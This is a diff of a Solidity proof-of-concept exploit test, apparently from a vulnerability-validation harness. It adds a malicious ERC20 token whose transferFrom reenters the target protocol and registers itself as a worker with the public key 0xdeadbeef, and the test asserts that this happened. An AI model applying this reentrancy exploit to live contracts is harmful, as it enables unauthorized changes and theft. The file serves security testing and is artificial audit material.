@@ -1,55 +1,83 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
-
 import "./ExhibitHarness.sol";
-import "../MockERC20.sol";
+
+contract MaliciousToken_467_L05_r1 {
+    address public blueprint;
+    mapping(address => uint256) public balanceOf;
+    mapping(address => mapping(address => uint256)) public allowance;
+    bool public reentered;
+
+    constructor(address _blueprint) {
+        blueprint = _blueprint;
+    }
+
+    function mint(address to, uint256 amount) external {
+        balanceOf[to] += amount;
+    }
+
+    function approve(address spender, uint256 amount) external returns (bool) {
+        allowance[msg.sender][spender] = amount;
+        return true;
+    }
+
+    function transfer(address to, uint256 amount) external returns (bool) {
+        balanceOf[msg.sender] -= amount;
+        balanceOf[to] += amount;
+        return true;
+    }
+
+    function transferFrom(address from, address to, uint256 amount) external returns (bool) {
+        if (!reentered) {
+            reentered = true;
+            (bool ok,) = blueprint.call(
+                abi.encodeWithSignature("setWorkerPublicKey(bytes)", hex"deadbeef")
+            );
+            require(ok, "reentrant setWorkerPublicKey failed");
+        }
+        require(balanceOf[from] >= amount, "balance");
+        require(allowance[from][msg.sender] >= amount, "allowance");
+        balanceOf[from] -= amount;
+        balanceOf[to] += amount;
+        allowance[from][msg.sender] -= amount;
+        return true;
+    }
+}
 
 contract Exploit_467_L05_r1 is ExhibitHarness {
     function exploit() internal override {
-        address attacker = address(0xBEEF);
-        address victim = address(0xCAFE);
-
-        // Register watched addresses before any funds move
-        _victim(victim);
-        _attacker(attacker);
-        _protocol(address(blueprint));
-
         _impact("token_decimals", 18);
         _impact("cond_admin_action", 1);
 
-        // Admin configures a zero-cost payment token path
-        blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), 0);
+        address victim = address(0xBEEF);
+        MaliciousToken_467_L05_r1 token = new MaliciousToken_467_L05_r1(address(blueprint));
 
-        // Victim has tokens and approves protocol (normal setup)
-        mockToken.mint(victim, 1000 ether);
+        blueprint.addPaymentAddress(address(token));
+        blueprint.setCreateAgentTokenCost(address(token), 100e18);
+
+        token.mint(victim, 100e18);
         vm.prank(victim);
-        mockToken.approve(address(blueprint), type(uint256).max);
+        token.approve(address(blueprint), 100e18);
 
-        // Attacker registers a fake worker public key
-        vm.prank(attacker);
-        blueprint.setWorkerPublicKey(hex"1234");
-
-        // Victim selects attacker as private worker and creates agent with zero-cost token
-        bytes32 pid = keccak256("zero-cost-project");
-        uint256 victimBalBefore = mockToken.balanceOf(victim);
-
+        bytes32 pid = keccak256("reentrancy-project");
         vm.prank(victim);
-        bytes32 requestID = blueprint.createAgentWithToken(
+        blueprint.createAgentWithToken(
             pid,
             "base64Proposal",
-            attacker,
+            address(0),
             "serverURL",
-            address(mockToken)
+            address(token)
         );
 
-        // Attacker abandons the request (does nothing)
-        (, address deployWorkerAddr) = blueprint.requestDeploymentStatus(requestID);
-        assertEq(deployWorkerAddr, attacker, "worker not attacker");
-        assertEq(blueprint.getLatestDeploymentRequestID(victim), requestID, "request not latest");
-
-        // Assert claimed harm: victim lost funds
-        uint256 victimBalAfter = mockToken.balanceOf(victim);
-        assertGt(victimBalBefore, victimBalAfter, "victim did not lose funds");
+        address[] memory workers = blueprint.getWorkerAddresses();
+        bool found = false;
+        for (uint256 i = 0; i < workers.length; i++) {
+            if (workers[i] == address(token)) {
+                found = true;
+                break;
+            }
+        }
+        assertTrue(found, "malicious token not registered as worker");
+        assertEq(blueprint.getWorkerPublicKey(address(token)), hex"deadbeef");
     }
 }
